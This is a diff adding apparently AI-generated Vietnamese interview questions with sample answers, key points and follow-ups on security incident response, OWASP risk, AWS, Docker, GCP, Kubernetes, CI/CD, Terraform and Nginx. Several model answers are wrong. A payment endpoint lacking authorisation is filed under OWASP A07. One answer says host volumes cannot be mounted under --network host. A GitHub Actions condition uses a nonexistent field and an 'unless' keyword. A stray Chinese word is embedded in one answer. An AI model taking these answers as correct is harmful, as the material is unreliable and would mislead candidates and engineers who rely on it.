+    "Kỹ năng thực hành Burp Suite trong kiểm tra file upload",
+    "Tác hại nếu script có thể chạy lệnh trong server"
+   ],
+   "commonMistakes": [
+    "Không xem xét các điều kiện về quyền truy cập của file",
+    "Chỉ xác định được vấn đề nhưng không có bước kiểm tra cụ thể",
+    "Bỏ qua việc đánh giá mức độ nguy hiểm nếu hệ thống có thể bị điều khiển từ xa"
+   ],
+   "followups": [
+    "Bạn sẽ làm gì để ngăn chặn upload file có thể thực thi?",
+    "Nếu bạn phát hiện file này trên hệ thống thực tế, bạn sẽ xử lý thế nào?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-senior-te-112",
+   "track": "cyber",
+   "level": "Senior",
+   "kind": "technical",
+   "topic": "Security Incident Response",
+   "tags": [
+    "incident-response",
+    "log-analysis",
+    "security-monitoring",
+    "threat-hunting"
+   ],
+   "question": "Trong một môi trường SIEM, bạn nhận được cảnh báo về một lượng lớn các request HTTP đến endpoint `/login` với mật khẩu bất hợp lệ. Bạn nhận thấy có thể có một cuộc tấn công brute-force xảy ra. Bạn sẽ sử dụng các công cụ nào để kiểm tra xem điều này có thật hay không và làm thế nào để ngăn chặn ngay khi phát hiện?",
+   "sampleAnswer": "Tôi sẽ phân tích log xem các request đến `/login` từ những địa chỉ IP nào, thời gian và số lần thử. Nếu nhận thấy có IP cố gắng nhập sai mật khẩu quá nhiều lần, tôi sẽ dùng công cụ như iptables hoặc firewall để block IP đó. Tôi cũng sẽ kiểm tra thêm xem hệ thống có log vào một service nào khác không và xem liệu có thể áp dụng rate limiting ở cấp proxy hay load balancer.",
+   "explanation": "Đánh giá khả năng phản hồi sự cố bảo mật trong môi trường SIEM, kỹ năng phân tích log và đưa ra biện pháp phòng ngừa hiệu quả.",
+   "keyPoints": [
+    "Phân tích log để xác định tấn công brute-force",
+    "Sử dụng firewall hoặc iptables để block IP",
+    "Kiểm tra xem có thể áp dụng rate limiting",
+    "Kỹ năng sử dụng công cụ SIEM để phát hiện sự cố",
+    "Biện pháp phòng ngừa ngay khi phát hiện"
+   ],
+   "commonMistakes": [
+    "Chỉ dừng lại ở việc báo cáo mà không ngăn chặn",
+    "Không phân tích rõ các dấu hiệu của brute-force",
+    "Sử dụng quá nhiều công cụ không cần thiết hoặc không phù hợp"
+   ],
+   "followups": [
+    "Bạn sẽ có biện pháp nào nếu bị tấn công từ IP khác?",
+    "Bạn có thể áp dụng phương pháp gì nếu không thể block IP ngay lập tức?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-senior-te-113",
+   "track": "cyber",
+   "level": "Senior",
+   "kind": "technical",
+   "topic": "Security in Linux environment",
+   "tags": [
+    "linux",
+    "security-audit",
+    "file-permissions",
+    "privilege-escalation"
+   ],
+   "question": "Trong thư mục `/tmp` có một file tên là `backup.sh`, bạn phát hiện file này không thuộc về bất kỳ ứng dụng nào đang chạy. Bạn nghi ngờ đây là file có thể bị khai thác để thực thi. Làm thế nào bạn sẽ xác minh và kiểm tra xem file này có thể tạo ra nguy cơ gì không?",
+   "sampleAnswer": "Tôi sẽ kiểm tra quyền truy cập của file, ví dụ như `ls -l backup.sh` để xem ai có thể đọc hoặc thực thi file đó. Sau đó, tôi sẽ chạy `cat backup.sh` để kiểm tra nội dung. Nếu file có chứa lệnh như `wget`, `curl` hoặc `sudo`, điều này có thể tạo ra khả năng bị khai thác. Tôi cũng sẽ kiểm tra lịch sử shell và xem có ai đã chạy file này gần đây không.",
+   "explanation": "Tập trung vào kỹ năng phân tích môi trường Linux và phát hiện các điểm yếu từ các file không rõ nguồn gốc.",
+   "keyPoints": [
+    "Kiểm tra quyền truy cập của file trong /tmp",
+    "Phân tích nội dung script để xem có lệnh nguy hiểm không",
+    "Xác minh file có thể được thực thi hay không",
+    "Kiểm tra lịch sử shell và hành vi người dùng",
+    "Kỹ năng phát hiện các threat từ hệ thống Linux"
+   ],
+   "commonMistakes": [
+    "Không kiểm tra quyền truy cập file trước khi phân tích nội dung",
+    "Chỉ xem nội dung mà không kiểm tra xem có thể thực thi được hay không",
+    "Bỏ qua việc kiểm tra lịch sử người dùng có chạy file này không"
+   ],
+   "followups": [
+    "Bạn sẽ xử lý file nếu xác định đây là nguy cơ?",
+    "Bạn có phương pháp nào để bảo vệ thư mục /tmp khỏi việc bị thêm script?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-senior-sc-114",
+   "track": "cyber",
+   "level": "Senior",
+   "kind": "scenario",
+   "topic": "OWASP Top 10 & Vulnerability Assessment",
+   "tags": [
+    "OWASP",
+    "vulnerability",
+    "assessment",
+    "web security"
+   ],
+   "question": "Bạn đang thực hiện đánh giá bảo mật cho một ứng dụng web thuộc lĩnh vực tài chính. Trong quá trình kiểm tra, bạn phát hiện endpoint `/api/v1/payment` không có kiểm soát phân quyền (RBAC) rõ ràng, cho phép bất kỳ người dùng nào truy cập và thực thi hành động thanh toán. Làm thế nào bạn sẽ đánh giá mức độ rủi ro của tình huống này trong bối cảnh OWASP Top 10?",
+   "sampleAnswer": "Tôi sẽ phân loại lỗi này là OWASP A07: Identification and Authentication Failures. Dựa trên kiểm tra, endpoint này có thể bị lợi dụng bởi kẻ tấn công để thực hiện giao dịch trái phép nếu không có kiểm tra xác thực và phân quyền chính xác. Cần đánh giá xem loại thanh toán nào được cho phép, liệu có bị giới hạn theo người dùng hay tài khoản hay không.",
+   "explanation": "Câu hỏi đánh giá khả năng phân tích rủi ro dựa trên OWASP Top 10, yêu cầu hiểu rõ các lỗi phổ biến và cách chúng có thể ảnh hưởng đến hệ thống thực tế. Trả lời đúng phải kết hợp giữa kỹ thuật kiểm tra và đánh giá tổn thất.",
+   "keyPoints": [
+    "Hiểu được OWASP A07",
+    "Phân tích rủi ro từ endpoint không kiểm soát RBAC",
+    "Xác định mức độ tổn thất có thể gây ra"
+   ],
+   "commonMistakes": [
+    "Không phân tích mối liên hệ giữa lỗi kiểm soát truy cập và OWASP Top 10",
+    "Quên đánh giá các tác động cụ thể như tài khoản bị hack hoặc tài chính bị mất"
+   ],
+   "followups": [
+    "Chúng ta có thể kiểm tra các log để xác minh xem endpoint này đã từng bị tấn công chưa?",
+    "Khi phát hiện lỗi này, bạn sẽ đề xuất gì để khắc phục?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-intern-te-115",
+   "track": "cloud",
+   "level": "Intern",
+   "kind": "technical",
+   "topic": "AWS EC2 & Security Groups",
+   "tags": [
+    "aws",
+    "ec2",
+    "security"
+   ],
+   "question": "Bạn cần triển khai một ứng dụng web trên AWS EC2, chỉ cho phép truy cập port 80 từ IP của CDN và port 22 từ địa chỉ IP cố định của bạn. Làm thế nào để cấu hình Security Group phù hợp?",
+   "sampleAnswer": "Tạo một Security Group với một ingress rule cho port 80 cho phép từ CIDR của CDN (ví dụ: 192.0.2.0/24), và một rule khác cho port 22 chỉ cho phép từ IP cố định của bạn. Đảm bảo các rule này được áp dụng đúng cho instance EC2.",
+   "explanation": "Câu hỏi kiểm tra hiểu biết về cách cấu hình bảo mật tài nguyên EC2 trên AWS, đặc biệt là việc phân quyền truy cập dựa trên CIDR và port.",
+   "keyPoints": [
+    "Security group là tường lửa logic cho EC2",
+    "Cấu hình ingress rule cho port 80 và 22",
+    "Sử dụng CIDR để giới hạn IP truy cập",
+    "Không sử dụng Rule mặc định nếu không cần",
+    "Kiểm tra nếu EC2 có thể truy cập từ đúng IP"
+   ],
+   "commonMistakes": [
+    "Quên cấu hình ingress rule cho port 80 hoặc 22",
+    "Dùng CIDR quá rộng khiến hệ thống bị lộ",
+    "Sử dụng Security Group mặc định không tắt các rule không cần thiết"
+   ],
+   "followups": [
+    "Nếu bạn có thêm một service khác chạy trên port 443, bạn sẽ cấu hình gì?",
+    "Bạn có thể dùng Network ACL (NACL) để bổ sung bảo mật không?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-intern-te-116",
+   "track": "cloud",
+   "level": "Intern",
+   "kind": "technical",
+   "topic": "Docker Networking & Volumes",
+   "tags": [
+    "docker",
+    "networking",
+    "volume"
+   ],
+   "question": "Trong một container Docker được chạy với tùy chọn `--network host`, bạn có thể mount volume từ host vào container không? Nếu không, lý do là gì?",
+   "sampleAnswer": "Không thể mount volume từ host vào container khi dùng network mode `host`. Vì trong trường hợp này, container chia sẻ network namespace với host và không có container filesystem riêng, nên việc mount volume không hoạt động như mong đợi.",
+   "explanation": "Đây là câu hỏi kiểm tra hiểu biết về mối quan hệ giữa Docker networking và volume khi sử dụng các tùy chọn đặc biệt như --network host.",
+   "keyPoints": [
+    "Docker host mode chia sẻ network namespace với host",
+    "Mount volume không hoạt động nếu container không có filesystem riêng",
+    "Tùy chọn network mode ảnh hưởng đến khả năng mount",
+    "Mount volume nên dùng với cách mạng mặc định",
+    "Cần hiểu rõ sự khác biệt giữa container và host"
+   ],
+   "commonMistakes": [
+    "Cho rằng mount volume luôn hoạt động trong mọi mode network",
+    "Không hiểu rõ cách thức chia sẻ namespace của Docker",
+    "Lầm tưởng mount volume có thể hoạt động với tất cả các tùy chọn container"
+   ],
+   "followups": [
+    "Bạn sẽ cấu hình volume như thế nào nếu container dùng network mode mặc định?",
+    "Khi nào bạn cần dùng `--network host` và khi nào không?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-intern-te-117",
+   "track": "cloud",
+   "level": "Intern",
+   "kind": "technical",
+   "topic": "GCP Compute Engine & Load Balancer",
+   "tags": [
+    "gcp",
+    "compute",
+    "lb"
+   ],
+   "question": "Trong GCP, khi bạn cấu hình một HTTP(S) Load Balancer, nó có thể forward traffic đến các instance chạy trên nhiều zone khác nhau không? Tại sao?",
+   "sampleAnswer": "Có. Load Balancer sẽ phân phối request đến các backend service, và backend này có thể bao gồm多个 instances ở nhiều zone khác nhau. Tuy nhiên, bạn cần đảm bảo rằng các instance đều được cấu hình đúng và có cùng health check.",
+   "explanation": "Câu hỏi kiểm tra hiểu biết về kiến trúc Load Balancer trong GCP, cách quản lý vùng (zone) giữa các instance.",
+   "keyPoints": [
+    "HTTP(S) Load Balancer hỗ trợ multi-zone",
+    "Backend service cần được cấu hình cho các instance ở nhiều zone",
+    "Health check phải được thiết lập đúng để LB hoạt động hiệu quả",
+    "Tính sẵn sàng cao của hệ thống là mục tiêu chính khi dùng multi-zone",
+    "Cần kiểm tra cấu hình zone khi tạo instances"
+   ],
+   "commonMistakes": [
+    "Cho rằng Load Balancer chỉ forwarding đến instance trong cùng một zone",
+    "Không thiết lập health check cho backend service",
+    "Quên cấu hình firewall cho các instance để nhận traffic từ LB"
+   ],
+   "followups": [
+    "Bạn có thể dùng multi-zone với external load balancer không?",
+    "Các instance trong backend service phải có gì giống nhau để đảm bảo hoạt động tốt?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-intern-te-118",
+   "track": "cloud",
+   "level": "Intern",
+   "kind": "technical",
+   "topic": "Kubernetes Pod Lifecycle",
+   "tags": [
+    "k8s",
+    "pod",
+    "lifecycle"
+   ],
+   "question": "Bạn thấy một Pod có trạng thái `Running` nhưng không nhận được traffic. Bạn kiểm tra `kubectl describe pod` và thấy log của container không có gì lạ. Điều gì có thể gây ra hiện tượng này?",
+   "sampleAnswer": "Có thể do service không được cấu hình đúng với label selector của Pod hoặc do probe không pass. Nếu Pod đang chạy nhưng không được expose qua service, nó sẽ không nhận traffic dù không lỗi.",
+   "explanation": "Kiểm tra khả năng suy luận về nguyên nhân khi Pod đang chạy nhưng không hoạt động đúng như mong đợi trong hệ thống Kubernetes.",
+   "keyPoints": [
+    "Pod có thể ở trạng thái Running nhưng ko được expose",
+    "Label selector của service phải khớp với label của Pod",
+    "Probe (liveness/readiness) có thể bị fail khiến Pod không nhận traffic",
+    "Kiểm tra lại cấu hình endpoint và service",
+    "Log container không luôn phản ánh lỗi networking"
+   ],
+   "commonMistakes": [
+    "Chỉ nhìn vào log và bỏ qua cấu hình service",
+    "Giả sử Pod đang chạy là đủ để nhận traffic",
+    "Không kiểm tra probe và health check của Pod"
+   ],
+   "followups": [
+    "Bạn sẽ kiểm tra gì tiếp theo trong trường hợp này?",
+    "Nếu service đúng nhưng không có endpoint, bạn làm sao?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-intern-te-119",
+   "track": "cloud",
+   "level": "Intern",
+   "kind": "technical",
+   "topic": "CI/CD with Jenkins & Docker",
+   "tags": [
+    "jenkins",
+    "cicd",
+    "docker"
+   ],
+   "question": "Bạn có pipeline CI/CD dùng Jenkins để build image Docker, push lên registry và deploy lên Kubernetes. Nếu image không build vì compile error không được báo lỗi trong step Jenkins, bạn sẽ làm gì để phát hiện sớm?",
+   "sampleAnswer": "Thêm bước kiểm tra (check) hoặc linting trong pipeline trước khi build image. Đồng thời bật logging chi tiết cho từng step để dễ theo dõi và cảnh báo khi có lỗi.",
+   "explanation": "Đây là kỹ năng thiết kế pipeline CI/CD tốt, đảm bảo phát hiện lỗi sớm để tránh deploy không ổn định.",
+   "keyPoints": [
+    "Không nên chỉ build image rồi push mà không kiểm tra bước trước",
+    "Cần có bước lint hoặc unit test trước khi build Docker",
+    "Jenkins job cần được cấu hình cảnh báo chi tiết",
+    "Log nên có mức độ rõ ràng để dễ theo dõi lỗi",
+    "Kiểm soát chất lượng từ đầu pipeline"
+   ],
+   "commonMistakes": [
+    "Chạy lệnh build mà không có kiểm tra trước",
+    "Không bật logging chi tiết trong các bước Jenkins",
+    "Bỏ qua unit test hoặc linting khi build image"
+   ],
+   "followups": [
+    "Bạn có thể làm gì để auto-retry nếu build thất bại?",
+    "Bạn có thể dùng artifact trong pipeline để đảm bảo image đúng phiên bản không?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-intern-te-120",
+   "track": "cloud",
+   "level": "Intern",
+   "kind": "technical",
+   "topic": "Linux Command & Process Management",
+   "tags": [
+    "linux",
+    "command",
+    "process"
+   ],
+   "question": "Trên một máy Linux, bạn chạy lệnh `nohup python3 app.py > output.log 2>&1 &`. Bạn muốn kiểm tra xem tiến trình này có vẫn đang chạy không. Làm thế nào để bạn làm điều đó?",
+   "sampleAnswer": "Sử dụng lệnh `ps aux | grep app.py` hoặc `jobs -l` nếu biết PID. Ngoài ra, có thể kiểm tra `tail -f output.log` để thấy log có ghi thêm hay không.",
+   "explanation": "Kiểm tra khả năng sử dụng lệnh hệ thống để quản lý và theo dõi tiến trình trong môi trường Linux.",
+   "keyPoints": [
+    "Dùng `ps` hoặc `jobs` để check tiến trình",
+    "Lệnh nohup có thể bị crash nếu không kiểm tra",
+    "Sử dụng `tail -f` để xem log real-time",
+    "Log redirection là quan trọng để dễ truy vết lỗi",
+    "Cần hiểu cách hoạt động của shell background process"
+   ],
+   "commonMistakes": [
+    "Chỉ dùng `ps aux` mà không lọc theo tên ứng dụng",
+    "Không kiểm tra log sau khi chạy nohup",
+    "Bỏ qua việc kiểm tra xem tiến trình có bị crash hay không"
+   ],
+   "followups": [
+    "Bạn có thể kiểm tra memory hoặc CPU sử dụng của tiến trình này không?",
+    "Nếu bạn muốn dừng tiến trình, bạn sẽ làm gì?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-intern-sc-121",
+   "track": "cloud",
+   "level": "Intern",
+   "kind": "scenario",
+   "topic": "Kubernetes Pod Scheduling",
+   "tags": [
+    "kubernetes",
+    "scheduling",
+    "node"
+   ],
+   "question": "Bạn đang triển khai một ứng dụng với yêu cầu tài nguyên lớn (CPU 4 cores, RAM 8GB) và có các Pod khác chạy trên cùng một node. Node đó không đủ tài nguyên để chạy thêm Pod nào khác. Bạn cần đặt annotation gì trong Pod manifest để buộc Kubernetes chỉ chạy Pod này trên một node đã có đủ tài nguyên?",
+   "sampleAnswer": "Bạn sẽ sử dụng annotation `scheduler.alpha.kubernetes.io/node-selector` hoặc thiết lập `nodeSelector` trong Pod spec. Ngoài ra, nếu bạn muốn đảm bảo rằng Pod chỉ chạy trên node cụ thể với tài nguyên phù hợp, bạn có thể dùng taint và toleration kết hợp với node affinity để kiểm soát.",
+   "explanation": "Câu hỏi kiểm tra khả năng hiểu về cách Kubernetes chọn node để deploy Pod, bao gồm các kỹ thuật như nodeSelector, node affinity, taint và toleration. Đây là kỹ năng thiết yếu khi quản lý hạ tầng container.",
+   "keyPoints": [
+    "Hiểu cách Kubernetes chọn node khi chạy Pod",
+    "Sử dụng node selector và node affinity để quản lý tài nguyên",
+    "Hiểu về taint và toleration trong việc kiểm soát Pod scheduling"
+   ],
+   "commonMistakes": [
+    "Chỉ dùng nodeSelector mà không kiểm tra tài nguyên",
+    "Không hiểu rõ sự khác biệt giữa nodeSelector và nodeAffinity",
+    "Sử dụng taint/toleration sai cách, dẫn đến Pod chạy không đúng nơi mong muốn"
+   ],
+   "followups": [
+    "Bạn có thể dùng annotation nào khác để ép buộc Pod chạy trên node cụ thể?",
+    "Khi một Pod không thể được schedule vì thiếu tài nguyên, bạn sẽ kiểm tra gì?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-intern-sc-122",
+   "track": "cloud",
+   "level": "Intern",
+   "kind": "scenario",
+   "topic": "Docker Networking",
+   "tags": [
+    "docker",
+    "networking"
+   ],
+   "question": "Bạn có một container chạy ứng dụng web và muốn kết nối tới một service bên ngoài (ví dụ: MySQL) nằm trên host mạng khác. Container của bạn không sử dụng `--network host`. Bạn cần cấu hình gì để container có thể truy cập IP của service bên ngoài?",
+   "sampleAnswer": "Container sẽ cần dùng `--network bridge` hoặc tạo một custom network, sau đó cấu hình DNS hoặc dùng container name để tra cứu. Nếu service ở bên ngoài và không nằm trong cùng mạng Docker, bạn nên sử dụng `--add-host` khi chạy container hoặc cấu hình DNS thủ công để resolve tên miền của service.",
+   "explanation": "Đây là kỹ năng thiết yếu khi làm việc với Docker network. Câu hỏi đánh giá khả năng hiểu cách các container giao tiếp với mạng bên ngoài và cấu hình networking phù hợp.",
+   "keyPoints": [
+    "Hiểu về Docker networks (bridge, host, none)",
+    "Cách connect container đến service bên ngoài",
+    "Sử dụng --add-host hoặc DNS config để resolve tên miền"
+   ],
+   "commonMistakes": [
+    "Chỉ dùng network host cho container có thể không an toàn",
+    "Không phân biệt giữa container networking và host networking",
+    "Quên cấu hình DNS khi kết nối container với service bên ngoài"
+   ],
+   "followups": [
+    "Bạn có thể dùng Docker Compose để quản lý mạng giữa nhiều container không?",
+    "Khi bạn dùng custom network, bạn có thể truy cập container từ host không?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-intern-sc-123",
+   "track": "cloud",
+   "level": "Intern",
+   "kind": "scenario",
+   "topic": "CI/CD Pipeline",
+   "tags": [
+    "cicd",
+    "github",
+    "jenkins"
+   ],
+   "question": "Bạn đang xây dựng pipeline CI/CD với GitHub Actions và muốn deploy một service mới lên môi trường staging sau khi code push vào branch `main`. Tuy nhiên, bạn không muốn pipeline chạy nếu commit message chứa từ `WIP` (Work in Progress). Làm thế nào để cấu hình điều kiện này trong workflow?",
+   "sampleAnswer": "Bạn có thể dùng điều kiện `if` trong job hoặc sử dụng `branches` và `paths` với các điều kiện filter. Ví dụ, thêm `if: github.event.commit_message != 'WIP'` vào job hoặc sử dụng `unless` để bỏ qua nếu commit message có chứa từ WIP.",
+   "explanation": "Đây là kỹ năng cần thiết khi xây dựng pipeline CI/CD tự động, kiểm tra logic điều kiện để tránh việc deploy không mong muốn.",
+   "keyPoints": [
+    "Sử dụng điều kiện trong GitHub Actions workflow",
+    "Kiểm soát trigger build dựa trên commit message",
+    "Hiểu cú pháp kiểm soát điều kiện trong YAML"
+   ],
+   "commonMistakes": [
+    "Không hiểu cú pháp điều kiện của GitHub Actions",
+    "Chỉ dùng một branch filter mà không kiểm tra nội dung commit",
+    "Sử dụng `if` sai cú pháp dẫn đến pipeline không chạy đúng logic"
+   ],
+   "followups": [
+    "Bạn có thể sử dụng Git tag để trigger deploy thay vì commit message không?",
+    "Khi bạn cần deploy cả staging và production, cách triển khai nào an toàn hơn?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-intern-sc-124",
+   "track": "cloud",
+   "level": "Intern",
+   "kind": "scenario",
+   "topic": "GCP Load Balancer",
+   "tags": [
+    "gcp",
+    "loadbalancer",
+    "networking"
+   ],
+   "question": "Bạn có một ứng dụng chạy trên GCP với 2 instances trong cùng một zone, và 1 instance ở zone khác. Bạn cấu hình HTTP Load Balancer dùng backend service với 2 backend buckets, mỗi backend bucket trỏ đến 1 instance trong zone tương ứng. Khi instance đầu tiên sập, bạn nhận được lỗi `503 Service Unavailable`. Tại sao điều này xảy ra?",
+   "sampleAnswer": "Điều này xảy ra có thể do backend service không có health check hoặc health check không đủ tốt để nhận biết instance đang bị sập. Ngoài ra, nếu backend bucket không có fallback hoặc không phân phối traffic đến backend còn hoạt động, thì sẽ gặp lỗi 503.",
+   "explanation": "Câu hỏi kiểm tra hiểu biết về cách cấu hình và hoạt động của GCP Load Balancer, từ backend service đến health check để đảm bảo sự ổn định khi một instance bị sập.",
+   "keyPoints": [
+    "Hiểu cấu trúc của HTTP(S) Load Balancer trong GCP",
+    "Tác động của health check đến việc phân phối traffic",
+    "Cấu hình fallback khi một backend không hoạt động"
+   ],
+   "commonMistakes": [
+    "Không hiểu rõ cách backend service xử lý health check",
+    "Chỉ cấu hình 1 instance cho một zone mà không có failover",
+    "Quên cấu hình backend buckets đúng cách"
+   ],
+   "followups": [
+    "Bạn sẽ kiểm tra health check config của backend service như thế nào?",
+    "Với ứng dụng lớn hơn, bạn nên dùng Global Load Balancer thay vì Regional không?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-intern-sc-125",
+   "track": "cloud",
+   "level": "Intern",
+   "kind": "scenario",
+   "topic": "Terraform State Management",
+   "tags": [
+    "terraform",
+    "state",
+    "synchronization"
+   ],
+   "question": "Bạn và đồng đội cùng làm việc trên một Terraform project, mỗi người đều có một branch riêng. Sau khi merge code vào main, bạn thấy Terraform plan báo rằng resource đã bị xóa bởi người khác khi bạn chưa pull latest. Bạn cần làm gì để đảm bảo không bị xung đột?",
+   "sampleAnswer": "Bạn nên pull latest code từ main, sau đó dùng `terraform init` và `terraform plan` lại. Nếu có thay đổi, bạn phải apply trước khi merge. Ngoài ra, nên sử dụng remote backend với locking (ví dụ: Terraform Cloud hoặc S3 + DynamoDB) để tránh xung đột đồng thời.",
+   "explanation": "Đây là kỹ năng cần thiết khi làm việc nhóm với Terraform, kiểm tra khả năng quản lý state, đồng bộ version và xử lý xung đột trong môi trường chung.",
+   "keyPoints": [
+    "Hiểu cách Terraform quản lý state",
+    "Sử dụng remote backend để tránh xung đột",
+    "Quy trình pull -> plan -> apply đúng cách"
+   ],
+   "commonMistakes": [
+    "Không pull code mới trước khi apply",
+    "Thiếu locking mechanism trong remote backend",
+    "Chạy plan không kiểm tra state trước"
+   ],
+   "followups": [
+    "Bạn sẽ thiết lập lock mechanism nào trong Terraform để đảm bảo an toàn?",
+    "Khi bạn cần rollback một resource bị thay đổi sai, làm thế nào?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-intern-sc-126",
+   "track": "cloud",
+   "level": "Intern",
+   "kind": "scenario",
+   "topic": "Nginx Configuration",
+   "tags": [
+    "nginx",
+    "reverse-proxy",
+    "configuration"
+   ],
+   "question": "Bạn có một website chạy trên 2 máy chủ với Nginx proxy phía trước. Bạn cấu hình upstream như sau: `upstream backend { server 10.0.1.10:8080 max_fails=3 fail_timeout=30s; server 10.0.2.10:8080 max_fails=3 fail_timeout=30s; }`. Nếu cả 2 máy chủ đều bị lỗi trong 30 giây, thì request sẽ trả về lỗi gì?",
+   "sampleAnswer": "Nếu cả hai backend server đều không khả dụng trong thời gian 30 giây, request sẽ bị trả về lỗi `502 Bad Gateway` vì Nginx không tìm được máy chủ nào có thể xử lý request.",
+   "explanation": "Câu hỏi đánh giá hiểu biết về cách hoạt động của proxy trong Nginx, cấu hình upstream và các chỉ số như max_fails, fail_timeout khi xử lý lỗi backend.",
+   "keyPoints": [
+    "Trình bày cấu hình upstream trong Nginx",
+    "Hiểu hiệu ứng của max_fails và fail_timeout",
+    "Hành vi Nginx khi không có backend hoạt động"
+   ],
+   "commonMistakes": [
+    "Không hiểu rõ sự khác biệt giữa max_fails và fail_timeout",
+    "Chỉ dùng 2 backend mà không tính đến fallback",
+    "Quên rằng Nginx trả về 502 nếu không có backend khả dụng"
+   ],
+   "followups": [
+    "Bạn có thể cấu hình một backup server trong upstream không?",
+    "Nếu bạn muốn retry request khi một backend không phản hồi, cần cấu hình gì?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-fresher-te-127",
+   "track": "cloud",
+   "level": "Fresher",
+   "kind": "technical",
+   "topic": "AWS EC2 & Networking",
+   "tags": [
+    "aws",
+    "ec2",
+    "networking",
+    "security"
+   ],
+   "question": "Bạn đang cấu hình một EC2 instance trên AWS để chạy ứng dụng web, và muốn nó chỉ nhận traffic từ một CDN cụ thể (ví dụ: CloudFront) và SSH từ IP cố định. Bạn cần thực hiện các bước nào để cấu hình điều này?",
+   "sampleAnswer": "Đầu tiên, bạn tạo một Security Group mới cho EC2 instance, thêm ingress rule cho port 80 và 443 chỉ cho phép từ IP của CDN (hoặc CIDR của CloudFront). Sau đó, thêm rule cho port 22 với IP cố định của bạn. Cuối cùng, gán Security Group này vào instance khi tạo hoặc sau đó.",
+   "explanation": "Câu hỏi kiểm tra khả năng hiểu về cách cấu hình mạng và bảo mật trong AWS EC2. Nhà tuyển dụng muốn kiểm tra kiến thức thực tế để đảm bảo người phỏng vấn có thể triển khai đúng cách một hạ tầng bảo mật.",
+   "keyPoints": [
+    "Tạo và cấu hình Security Group",
+    "Thiết lập ingress rule cho port 80/443 từ CDN",
+    "Cấu hình port 22 từ IP cố định",
+    "Ánh xạ Security Group vào EC2 instance"
+   ],
+   "commonMistakes": [
+    "Quên cấu hình port SSH hoặc cho phép truy cập từ tất cả IP",
+    "Sử dụng CIDR không chính xác cho CDN",
+    "Chưa gán đúng Security Group vào instance"
+   ],
+   "followups": [
+    "Bạn có thể sử dụng ACL (Network ACL) để bổ sung thêm lớp bảo mật không?",
+    "Nếu bạn dùng ELB, bạn cần cấu hình Security Group của ELB như thế nào?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-fresher-te-128",
+   "track": "cloud",
+   "level": "Fresher",
+   "kind": "technical",
+   "topic": "Docker Networking",
+   "tags": [
+    "docker",
+    "networking",
+    "container"
+   ],
+   "question": "Bạn có một container chạy ứng dụng web và muốn kết nối tới một service bên ngoài như MySQL hoặc Redis nằm trên host mạng khác. Bạn nên cấu hình network mode nào cho container để đảm bảo giao tiếp ổn định?",
+   "sampleAnswer": "Nên dùng `--network host` nếu container cần truy cập trực tiếp vào các service bên ngoài mà không qua NAT, hoặc dùng `--network bridge` và expose port nếu cần thiết. Ngoài ra, có thể cấu hình network riêng trong Docker để đảm bảo giao tiếp giữa container và service bên ngoài.",
+   "explanation": "Đây là kỹ năng thực tế trong việc xây dựng container mạng đúng cách khi triển khai ứng dụng với các dịch vụ external. Kiến thức về networking trong Docker là cơ sở để xây dựng hệ thống container linh hoạt.",
+   "keyPoints": [
+    "Hiểu cách Docker network mode hoạt động",
+    "Cách cấu hình kết nối từ container đến service ngoài",
+    "Tác động của `--network host` và `bridge` đến giao tiếp mạng",
+    "Cấu hình port expose và routing"
+   ],
+   "commonMistakes": [
+    "Sử dụng `--network default` mà không hiểu rõ các mode",
+    "Không cấu hình đúng port giữa container và service ngoài",
+    "Quên kiểm tra firewall hoặc iptables trên host"
+   ],
+   "followups": [
+    "Nếu bạn cần expose nhiều port, nên dùng cách nào?",
+    "Trong trường hợp dùng Docker Compose, cách cấu hình như thế nào?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cloud-fresher-te-129",
+   "track": "cloud",
+   "level": "Fresher",
+   "kind": "technical",
+   "topic": "Linux Process Management",
+   "tags": [
+    "linux",
+    "process",
+    "shell",
+    "monitoring"
+   ],
+   "question": "Trên một máy Linux, bạn chạy lệnh `nohup python3 app.py > output.log 2>&1 &`. Bạn muốn kiểm tra xem tiến trình này có vẫn đang chạy hay không. Bạn sẽ dùng lệnh nào để làm điều đó?",
+   "sampleAnswer": "Bạn có thể dùng `ps aux | grep python3` hoặc `jobs -l` để kiểm tra tiến trình đang chạy. Ngoài ra, bạn có thể dùng `pgrep -f app.py` để xác định PID của process, sau đó dùng `kill -0 <PID>` để kiểm tra xem nó còn sống hay không.",
+   "explanation": "Kiến thức về quản lý tiến trình là một kỹ năng cốt lõi trong Linux. Nhà tuyển dụng muốn kiểm tra bạn có thể kiểm tra và xử lý các tiến trình nền một cách hiệu quả không.",
+   "keyPoints": [
+    "Dùng `ps` hoặc `jobs` để kiểm tra tiến trình",
+    "Sử dụng `pgrep` để tìm PID của tiến trình cụ thể",
+    "Kiểm tra trạng thái của tiến trình với `kill -0`",
+    "Hiểu ý nghĩa `nohup`, `&`, `2>&1` trong lệnh shell"
+   ],
+   "commonMistakes": [
+    "Sử dụng `ps aux | grep app.py` nhưng không lọc đúng process",
+    "Không biết cách kiểm tra nếu process ở background",
+    "Quên kiểm tra file log nếu không có output trên terminal"
+   ],
+   "followups": [
